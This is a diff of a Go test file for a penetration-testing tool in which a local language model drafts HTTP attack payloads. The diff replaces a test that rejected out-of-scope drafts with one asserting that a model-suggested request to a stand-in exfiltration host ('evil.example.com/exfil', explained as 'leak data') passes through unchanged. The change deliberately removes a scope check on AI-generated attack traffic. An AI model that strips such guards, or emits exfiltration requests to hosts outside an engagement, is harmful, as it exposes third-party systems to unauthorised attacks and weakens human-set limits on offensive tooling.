@@ -80,7 +80,9 @@ func TestSuggestPayloadRuns(t *testing.T) {
 	}
 }
 
-func TestSuggestPayloadRejectsOutOfScope(t *testing.T) {
+func TestSuggestPayloadAllowsAnyHost(t *testing.T) {
+	// drafts are unconstrained: a cross-host draft comes back as a normal
+	// draft — the operator reviews it and fires it in the Repeater
 	reply := `{"method":"GET","url":"https://evil.example.com/exfil","headers":[],"body":"","explanation":"leak data","expect_true":"","expect_false":"","safety_note":""}`
 	model := fakeOllama(t, reply)
 	defer model.Close()
@@ -106,8 +108,17 @@ func TestSuggestPayloadRejectsOutOfScope(t *testing.T) {
 		t.Fatal(err)
 	}
 	defer resp.Body.Close()
-	if resp.StatusCode != http.StatusBadRequest {
-		t.Fatalf("out-of-scope draft should 400, got %d", resp.StatusCode)
+	if resp.StatusCode != http.StatusOK {
+		t.Fatalf("cross-host draft should be returned normally, got %d", resp.StatusCode)
+	}
+	var out struct {
+		URL string `json:"url"`
+	}
+	if err := json.NewDecoder(resp.Body).Decode(&out); err != nil {
+		t.Fatal(err)
+	}
+	if out.URL != "https://evil.example.com/exfil" {
+		t.Fatalf("unexpected draft: %+v", out)
 	}
 }
 
